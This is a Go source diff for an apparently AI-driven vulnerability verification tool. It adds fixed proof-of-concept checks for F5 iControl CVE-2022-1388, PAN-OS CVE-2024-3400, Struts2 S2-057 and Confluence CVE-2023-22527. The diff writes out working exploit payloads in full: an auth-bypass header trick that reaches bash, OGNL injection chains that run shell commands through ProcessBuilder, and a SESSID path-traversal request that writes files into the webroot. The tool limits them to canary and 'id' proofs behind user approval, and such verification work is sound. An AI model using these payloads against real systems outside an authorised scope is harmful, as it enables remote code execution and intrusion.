@@ -6,11 +6,17 @@ package tools
 //
 // EKSPLOITASI NATIVE, BOUNDED (DESIGN/SECURITY.md §8):
 //   - RiskLevel=high → gate manifest M-A (persetujuan user per task).
-//   - Korpus 6 check CVE TETAP (payload + matcher dibangun tool):
-//     Log4Shell (OOB), Shellshock, Apache traversal/RCE, Struts2,
-//     Confluence, Drupalgeddon2. TIDAK ADA eksekusi skrip eksploit pihak
-//     ketiga (bukan metasploit/searchsploit); tidak ada relay payload
-//     dari model — model hanya memilih CVE dari daftar korpus.
+//   - Korpus 11 check (10 CVE) TETAP (payload + matcher dibangun tool):
+//     Log4Shell (OOB), Shellshock, Apache traversal/RCE, Struts2
+//     (CVE-2017-5638 + S2-057), Confluence (CVE-2022-26134 + 22527),
+//     Drupalgeddon2, F5 iControl (CVE-2022-1388), PAN-OS (CVE-2024-3400,
+//     bukti tulis-baca file canary). TIDAK ADA eksekusi skrip eksploit
+//     pihak ketiga (bukan metasploit/searchsploit); tidak ada relay
+//     payload dari model — model hanya memilih CVE dari daftar korpus.
+//   - Check CVE-2024-3400 (PAN-OS) membuktikan LANGKAH TULIS satu file
+//     canary di webroot (404 → tulis → ≠404), diverifikasi canary kedua;
+//     langkah eksekusi penuh via cron bersifat out-of-band dan TIDAK
+//     dijalankan.
 //   - Konfirmasi berlapis: baseline tanpa payload tidak boleh memuat
 //     signature; payload mentah tidak boleh ter-echo; check berbasis
 //     canary diverifikasi ulang dengan canary KEDUA independen; check
@@ -44,10 +50,12 @@ const (
 	// (TestCVEPocCapCoversFullPass menjaga sinkron):
 	//
 	//	baseline                                             = 1
-	//	5 check in-band x (attempt + verifikasi)             = 10
+	//	8 check in-band x (attempt + verifikasi)             = 16
+	//	S2-057 flow (maks 2 langkah) x (attempt + verifikasi) = 4
+	//	PAN-OS flow (3 langkah) x (attempt + verifikasi)     = 6
 	//	Log4Shell OOB: UA + param                            = 2
 	//	-----------------------------------------------------------
-	//	total                                               = 13
+	//	total                                               = 29
 	//
 	// Cap 48 menyisakan ruang kepala. Cap membatasi trafik (anti-spam),
 	// bukan menjamin enumerasi; urutan tetap (slice) → deterministik.
@@ -90,6 +98,13 @@ type cveCheck struct {
 
 	// match: bukti di respons? (in-band; body sudah dipotong).
 	match func(body string, hdr http.Header, canary string) (string, bool)
+
+	// flow: check multi-langkah (mis. tulis-baca file PAN-OS). Bila
+	// non-nil, build/verifyBuild/match tidak dipakai: flow menjalankan
+	// seluruh urutan untuk satu canary dan mengembalikan bukti + status.
+	// Verifikasi = flow kedua dengan canary baru (dua canary independen).
+	// errExploitBudget dari flow = anggaran habis → skip jujur.
+	flow func(ctx context.Context, c *vulnClient, target, canary string, used *int) (string, bool, error)
 
 	// tokens: fragmen payload mentah — kemunculan di body (yang tidak ada
 	// di baseline) = echo/debug → tolak.
@@ -197,6 +212,81 @@ var cvePocCorpus = []cveCheck{
 		},
 	},
 	{
+		cve: "CVE-2022-1388", label: "f5-icontrol",
+		note: "F5 BIG-IP iControl REST auth bypass → util/bash (commandResult)",
+		build: func(canary string) cveReq {
+			return cveReq{
+				method: "POST", path: "/mgmt/tm/util/bash",
+				header: map[string]string{
+					// Trik bypass: Connection menyelundupkan X-F5-Auth-Token
+					// (nilai dummy) + Basic admin: — kredensial tidak
+					// divalidasi saat token hadir lewat Connection.
+					"Connection":      "keep-alive, X-F5-Auth-Token",
+					"X-F5-Auth-Token": "a",
+					"Authorization":   "Basic YWRtaW46", // base64("admin:")
+					"Content-Type":    "application/json",
+				},
+				body: `{"command":"run","utilCmdArgs":"-c 'echo ` + canary + `; id'"}`,
+			}
+		},
+		match: cveMatchF5,
+		// tokens sengaja kosong: respons SAH juga memuat utilCmdArgs (echo
+		// argumen perintah), jadi gerbang anti-echo berbasis token tidak
+		// bisa dipakai — matcher sendiri mensyaratkan commandResult +
+		// canary + output `id` yang tidak bisa dipalsukan echo polos.
+	},
+	{
+		cve: "CVE-2024-3400", label: "panos-hipreport",
+		note: "PAN-OS GlobalProtect SESSID traversal — bukti tulis file canary (404 → tulis → ≠404)",
+		// Check multi-langkah: GET (harus 404) → POST tulis via SESSID →
+		// GET (≠404). Verifikasi = urutan penuh dengan canary kedua.
+		flow: cveFlowPanOS,
+	},
+	{
+		cve: "CVE-2018-11776", label: "struts2-s2-057",
+		note: "Struts2 S2-057 namespace OGNL — dua keluarga bootstrap (2.3.x _memberAccess / 2.5.x DEFAULT_MEMBER_ACCESS)",
+		// Dua keluarga payload TIDAK ekuivalen (beda versi Struts), jadi
+		// bukan build/verifyBuild: flow mencoba keduanya berurutan per
+		// canary; verifikasi = flow kedua dengan canary baru (keluarga
+		// yang sama harus mengeksekusi ulang).
+		flow: cveFlowS2057,
+	},
+	{
+		cve: "CVE-2023-22527", label: "confluence-text-inline",
+		note: "Confluence text-inline.vm OGNL (label breakout, output di header X-Cmd-Response)",
+		// Execute.exec hanya memakai argumen PERTAMA sebagai SATU string
+		// untuk Runtime.exec (tanpa shell) — PoC publik mengeksekusi satu
+		// perintah polos ({'whoami'}). Bukti: canary dikonkatenasi di
+		// OGNL dengan output `id` dari Execute ({"id"}) — bukan perintah
+		// gabungan (yang akan gagal tanpa shell).
+		build: func(canary string) cveReq {
+			label := `\u0027+#request\u005b\u0027.KEY_velocity.struts2.context\u0027\u005d.internalGet(\u0027ognl\u0027).findValue(#parameters.x,{})+\u0027`
+			poc := "@org.apache.struts2.ServletActionContext@getResponse().setHeader('X-Cmd-Response','" + canary +
+				" '+(new freemarker.template.utility.Execute()).exec({\"id\"}))"
+			return cveReq{
+				method: "POST", path: "/template/aui/text-inline.vm",
+				header: map[string]string{"Content-Type": "application/x-www-form-urlencoded"},
+				body:   url.Values{"label": {label}, "x": {poc}}.Encode(),
+			}
+		},
+		// Verifikasi independen: varian label kedua (bootstrap get() ala
+		// nuclei + param `poc`), teknik breakout berbeda dari build.
+		verifyBuild: func(canary string) cveReq {
+			label := `aaa\u0027+#request.get(\u0027.KEY_velocity.struts2.context\u0027).internalGet(\u0027ognl\u0027).findValue(#parameters.poc[0],{})+\u0027`
+			poc := "@org.apache.struts2.ServletActionContext@getResponse().setHeader('X-Cmd-Response','" + canary +
+				" '+(new freemarker.template.utility.Execute()).exec({\"id\"}))"
+			return cveReq{
+				method: "POST", path: "/template/aui/text-inline.vm",
+				header: map[string]string{"Content-Type": "application/x-www-form-urlencoded"},
+				body:   url.Values{"label": {label}, "poc": {poc}}.Encode(),
+			}
+		},
+		match: cveMatchConfluence,
+		tokens: []string{
+			"text-inline.vm", "findValue", "KEY_velocity.struts2.context", "setHeader",
+		},
+	},
+	{
 		cve: "CVE-2021-44228", label: "log4shell-jndi", oob: true,
 		note:   "Log4Shell ${jndi:ldap://...} via UA + query param (OOB)",
 		tokens: []string{"${jndi:", "ldap://"},
@@ -270,12 +360,12 @@ func CVEPoc() *registry.Tool {
 		MitreName:   "Exploit Public-Facing Application",
 		ChainStates: []string{"confirmed"},
 		MaxTargets:  exploitMaxTargets,
-		Description: "Verify named CVEs on user-approved URLs with an embedded fixed corpus of PoC checks (CVE-2021-44228 Log4Shell via OOB callback, CVE-2014-6271 Shellshock, CVE-2021-41773/42013 Apache traversal+RCE, CVE-2017-5638 Struts2, CVE-2022-26134 Confluence, CVE-2018-7600 Drupalgeddon2) using fixed tool-built payloads and recon-only proof commands (id). Canary-based hits are re-verified with a second independent canary; file-read hits with a second encoding variant; OOB hits require the transient callback listener to record an inbound connection carrying the per-target canary (it writes nothing back). No third-party exploit scripts; hard request cap per target. Requires user approval.",
+		Description: "Verify named CVEs on user-approved URLs with an embedded fixed corpus of 11 PoC checks (10 CVEs: CVE-2021-44228 Log4Shell via OOB callback, CVE-2014-6271 Shellshock, CVE-2021-41773/42013 Apache traversal+RCE, CVE-2017-5638 Struts2, CVE-2018-11776 Struts2 S2-057, CVE-2022-26134 + CVE-2023-22527 Confluence, CVE-2018-7600 Drupalgeddon2, CVE-2022-1388 F5 iControl, CVE-2024-3400 PAN-OS) using fixed tool-built payloads and recon-only proof commands (id). Canary-based hits are re-verified with a second independent canary; file-read hits with a second encoding variant; OOB hits require the transient callback listener to record an inbound connection carrying the per-target canary (it writes nothing back). The PAN-OS check proves only the file-write step (one canary-named file in the webroot, 404 -> written -> not-404); the cron RCE step is out-of-band and not performed. No third-party exploit scripts; hard request cap per target. Requires user approval.",
 		Params: []registry.Param{
 			{Name: "targets", Type: registry.ParamURL, Required: true,
 				Description: "Target URL(s) at the application root, http(s)://host/ (user-defined targets only); checks are sent relative to the origin root; may reference a previous task with task:<task_id>"},
 			{Name: "cves", Type: registry.ParamString, Default: "",
-				Description: "Comma-separated subset of the corpus: CVE-2021-44228,CVE-2014-6271,CVE-2021-41773,CVE-2017-5638,CVE-2022-26134,CVE-2018-7600 (alias: CVE-2021-42013). Default: all six"},
+				Description: "Comma-separated subset of the corpus: CVE-2021-44228,CVE-2014-6271,CVE-2021-41773,CVE-2017-5638,CVE-2018-11776,CVE-2022-26134,CVE-2023-22527,CVE-2018-7600,CVE-2022-1388,CVE-2024-3400 (alias: CVE-2021-42013). Default: all ten"},
 			{Name: "callback", Type: registry.ParamString, Default: "",
 				Description: "Bind address for the transient OOB listener as literal IP:port the TARGET can reach (e.g. 192.168.1.10:1389); 0.0.0.0/:: rejected. Required for the Log4Shell check; without it OOB checks are skipped with a note"},
 			{Name: "timeout_ms", Type: registry.ParamInt, Default: int64(8000), Min: i64(500), Max: i64(30000),
@@ -372,10 +462,12 @@ func runCVEPoc(ctx context.Context, in registry.Input, ev registry.Emitter) (reg
 	}
 
 	notes := []string{
-		"Eksploitasi BOUNDED: korpus 6 check CVE TETAP (payload + matcher dibangun tool) — tanpa skrip eksploit pihak ketiga, tanpa relay payload dari model",
+		"Eksploitasi BOUNDED: korpus 11 check (10 CVE) TETAP (payload + matcher dibangun tool) — tanpa skrip eksploit pihak ketiga, tanpa relay payload dari model",
 		fmt.Sprintf("cap keras %d request/target, %d target — server kebal berhenti saat cap", cvePocMaxReqPerTarget, exploitMaxTargets),
 		"check dikirim relatif ke root origin target (mis. /cgi-bin/..., /user/register) — pilih URL root aplikasi sebagai target",
 		"konfirmasi in-band: baseline tidak memuat signature, payload mentah tidak ter-echo, hit berbasis canary diverifikasi canary KEDUA independen, hit file-read diverifikasi varian encoding kedua",
+		"konfirmasi flow (PAN-OS, S2-057): urutan penuh dijalankan ulang dengan canary kedua — bukti harus reproducible per canary",
+		"check PAN-OS CVE-2024-3400 hanya membuktikan langkah TULIS satu file canary (404 → tulis → ≠404); eksekusi penuh via cron out-of-band, tidak dijalankan",
 		"konfirmasi OOB (Log4Shell): listener mencatat koneksi masuk yang memuat canary per-target di byte pertama; koneksi connect-only tidak pernah lolos",
 		oobNote,
 	}
@@ -459,6 +551,52 @@ func cvePocOne(ctx context.Context, c *vulnClient, target string, cveFilter map[
 			oc.results = append(oc.results, cvePocResult{
 				Target: target, CVE: chk.cve, Check: chk.label, Technique: "oob",
 				Remote: remote, Evidence: ev, Requests: used,
+			})
+			continue
+		}
+
+		// Check multi-langkah (flow): seluruh urutan dijalankan untuk
+		// canary pertama; verifikasi = urutan penuh dengan canary kedua.
+		if chk.flow != nil {
+			canary1 := exploitCanary()
+			ev1, hit1, err1 := chk.flow(ctx, c, target, canary1, &used)
+			if errors.Is(err1, errExploitBudget) {
+				exhausted = true
+				break
+			}
+			if err1 != nil || !hit1 {
+				continue
+			}
+			canary2 := exploitCanary()
+			ev2, hit2, err2 := chk.flow(ctx, c, target, canary2, &used)
+			if errors.Is(err2, errExploitBudget) {
+				exhausted = true
+				oc.counters["unverified_hits"]++
+				note(fmt.Sprintf("%s: verifikasi terpotong anggaran request — hit tidak dilaporkan", chk.cve))
+				break
+			}
+			if err2 != nil {
+				oc.counters["unverified_hits"]++
+				note(fmt.Sprintf("%s: hit pertama tidak bisa diverifikasi (request kedua gagal)", chk.cve))
+				continue
+			}
+			if !hit2 {
+				oc.counters["unverified_hits"]++
+				note(fmt.Sprintf("%s: hit pertama gugur verifikasi kedua — tidak dilaporkan", chk.cve))
+				continue
+			}
+			confirmed = true
+			oc.counters["confirmed"]++
+			ev := fmt.Sprintf("verifikasi kedua juga lolos (%s); bukti: %s", chk.note, ev2)
+			oc.samples = append(oc.samples, fmt.Sprintf("confirmed %s @ %s (check=%s technique=flow)", chk.cve, target, chk.label))
+			oc.rows = append(oc.rows, registry.Row{
+				Target: target, State: "confirmed",
+				Detail: sanitizeDetail(fmt.Sprintf("%s (%s): %s", chk.cve, chk.label, ev)),
+				Extra:  extraJSON(map[string]any{"cve": chk.cve, "check": chk.label, "technique": "flow", "evidence": ev1}),
+			})
+			oc.results = append(oc.results, cvePocResult{
+				Target: target, CVE: chk.cve, Check: chk.label, Technique: "flow",
+				Evidence: ev, Requests: used,
 			})
 			continue
 		}
@@ -701,4 +839,170 @@ func cveMatchConfluence(_ string, hdr http.Header, canary string) (string, bool)
 		return line, true
 	}
 	return "", false
+}
+
+// cveMatchF5: respons util/bash (CVE-2022-1388) memuat field JSON
+// commandResult (hasil eksekusi, BUKAN bagian request) + canary +
+// output `id` di dalamnya. Gerbang anti-echo berbasis token tidak dipakai:
+// respons sah juga memuat utilCmdArgs (echo argumen perintah); echo polos
+// tetap gugur karena request tidak memuat kata "commandResult".
+func cveMatchF5(body string, _ http.Header, canary string) (string, bool) {
+	i := strings.Index(body, "commandResult")
+	if i < 0 {
+		return "", false
+	}
+	rest := body[i:]
+	if !strings.Contains(rest, canary) || !cmdHasIDOutput(rest) {
+		return "", false
+	}
+	if line, ok := exploitSigLine(rest, canary, cvePocPreviewLen); ok {
+		return line, true
+	}
+	return "", false
+}
+
+// cveS2057Exprs: dua keluarga payload S2-057 TETAP. Keluarga 1
+// (allowStaticMethodAccess + ProcessBuilder + IOUtils→OutputStream, ala
+// 2.3.x) dan keluarga 2 (DEFAULT_MEMBER_ACCESS + OgnlUtil clear +
+// getWriter, ala 2.5.x). Beda versi Struts → TIDAK ekuivalen; flow
+// mencoba keduanya berurutan.
+//
+// Perintah recon `echo <canary> $(id)` (substitusi, TANPA `;`): titik-koma
+// di path akan dipotong Tomcat sebagai parameter path sebelum Struts
+// melihatnya — PoC publik pun menghindari `;` di namespace.
+func cveS2057Exprs(canary string) []string {
+	return []string{
+		"${(#_memberAccess['allowStaticMethodAccess']=true)." +
+			"(#cmd='echo " + canary + " $(id)')." +
+			"(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win')))." +
+			"(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'bash','-c',#cmd}))." +
+			"(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start())." +
+			"(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream()))." +
+			"(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}",
+		"${(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)." +
+			"(#ct=#request['struts.valueStack'].context)." +
+			"(#cr=#ct['com.opensymphony.xwork2.ActionContext.container'])." +
+			"(#ou=#cr.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class))." +
+			"(#ou.getExcludedPackageNames().clear()).(#ou.getExcludedClasses().clear())." +
+			"(#ct.setMemberAccess(#dm))." +
+			"(#cmd='echo " + canary + " $(id)')." +
+			"(#cmds={'bash','-c',#cmd})." +
+			"(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start())." +
+			"(#w=@org.apache.struts2.ServletActionContext@getResponse().getWriter())." +
+			"(#w.println(@org.apache.commons.io.IOUtils@toString(#process.getInputStream()))).(#w.close())}",
+	}
+}
+
+// cveS2057Escape meng-escape expr untuk dipakai sebagai segmen path:
+// semua byte non-unreserved di-escape, KECUALI `/` yang dibiarkan mentah —
+// mengikuti PoC publik (argumen shell seperti `/c` dan `/etc/passwd` harus
+// sampai apa adanya; %2F ditolak Tomcat secara default).
+func cveS2057Escape(expr string) string {
+	var b strings.Builder
+	b.Grow(len(expr) * 2)
+	for i := 0; i < len(expr); i++ {
+		ch := expr[i]
+		switch {
+		case ch >= 'a' && ch <= 'z', ch >= 'A' && ch <= 'Z', ch >= '0' && ch <= '9',
+			ch == '-', ch == '_', ch == '.', ch == '~', ch == '/':
+			b.WriteByte(ch)
+		default:
+			fmt.Fprintf(&b, "%%%02X", ch)
+		}
+	}
+	return b.String()
+}
+
+// cveS2057Suffixes: action per keluarga (path publik PoC memakai
+// /help.action dan /actionChain1.action).
+var cveS2057Suffixes = []string{"/help.action", "/actionChain1.action"}
+
+// cveS2057Tokens: fragmen payload mentah untuk gerbang anti-echo flow
+// (baseline tidak tersedia di flow — kemunculan apa pun = refleksi).
+var cveS2057Tokens = []string{
+	"_memberAccess", "allowStaticMethodAccess", "DEFAULT_MEMBER_ACCESS", "ProcessBuilder",
+}
+
+// cveFlowS2057: coba kedua keluarga payload S2-057 berurutan untuk satu
+// canary; keluarga pertama yang mem-bukti menang. Verifikasi = flow kedua
+// dengan canary baru (keluarga yang sama harus mengeksekusi ulang).
+func cveFlowS2057(ctx context.Context, c *vulnClient, target, canary string, used *int) (string, bool, error) {
+	exprs := cveS2057Exprs(canary)
+	for i, expr := range exprs {
+		_, hdr, body, err := cveFetch(ctx, c, target, cveReq{
+			method: "GET", path: "/" + cveS2057Escape(expr) + cveS2057Suffixes[i],
+		}, used)
+		if errors.Is(err, errExploitBudget) {
+			return "", false, err
+		}
+		if err != nil {
+			continue
+		}
+		if exploitTokensReflected(body, cveS2057Tokens, "") {
+			continue
+		}
+		if ev, ok := cveMatchShellshock(body, hdr, canary); ok {
+			return fmt.Sprintf("keluarga payload %d (%s): %s", i+1, strings.TrimPrefix(cveS2057Suffixes[i], "/"), ev), true, nil
+		}
+	}
+	return "", false, nil
+}
+
+// cveFlowPanOS: bukti TULIS-BACA file canary CVE-2024-3400 (tiga langkah):
+// GET file (harus 404) → POST hipreport dengan Cookie SESSID traversal
+// (menulis file ke webroot) → GET ulang (≠404 = file ada). Hanya langkah
+// tulis yang dijalankan; langkah eksekusi penuh via cron bersifat
+// out-of-band dan TIDAK dilakukan. Satu file canary bernama acak per
+// percobaan; verifikasi = urutan penuh dengan canary kedua.
+func cveFlowPanOS(ctx context.Context, c *vulnClient, target, canary string, used *int) (string, bool, error) {
+	path := "/global-protect/portal/images/" + canary + ".txt"
+
+	// Langkah 1: file belum ada → 404 (kalau bukan 404, tidak bisa
+	// dibedakan dari file yang memang ada → jangan klaim).
+	st1, _, _, err := cveFetch(ctx, c, target, cveReq{method: "GET", path: path}, used)
+	if errors.Is(err, errExploitBudget) {
+		return "", false, err
+	}
+	if err != nil {
+		return "", false, err
+	}
+	if st1 != http.StatusNotFound {
+		return "", false, nil
+	}
+
+	// Langkah 2: tulis lewat traversal SESSID (body form TETAP dari PoC
+	// publik; isi field tidak dieksekusi — hanya nama file canary yang
+	// berarti).
+	_, _, body2, err := cveFetch(ctx, c, target, cveReq{
+		method: "POST", path: "/ssl-vpn/hipreport.esp",
+		header: map[string]string{
+			"Content-Type": "application/x-www-form-urlencoded",
+			"Cookie":       "SESSID=/../../../var/appweb/sslvpndocs" + path + ";",
+		},
+		body: "user=global&portal=global&authcookie=e51140e4-4ee3-4ced-9373-96160d68&domain=global&computer=global&client-ip=global&client-ipv6=global&md5-sum=global&gwHipReportCheck=global",
+	}, used)
+	if errors.Is(err, errExploitBudget) {
+		return "", false, err
+	}
+	if err != nil {
+		return "", false, err
+	}
+	// Anti-echo: respons yang meng-echo path traversal mentah = refleksi
+	// (atau halaman debug), bukan bukti tulis.
+	if strings.Contains(body2, "../../../") {
+		return "", false, nil
+	}
+
+	// Langkah 3: file sekarang ada → ≠404 (403/200).
+	st3, _, _, err := cveFetch(ctx, c, target, cveReq{method: "GET", path: path}, used)
+	if errors.Is(err, errExploitBudget) {
+		return "", false, err
+	}
+	if err != nil {
+		return "", false, err
+	}
+	if st3 == http.StatusNotFound {
+		return "", false, nil
+	}
+	return fmt.Sprintf("file canary %s.txt: 404 → ditulis via SESSION traversal → HTTP %d (file ada)", canary, st3), true, nil
 }
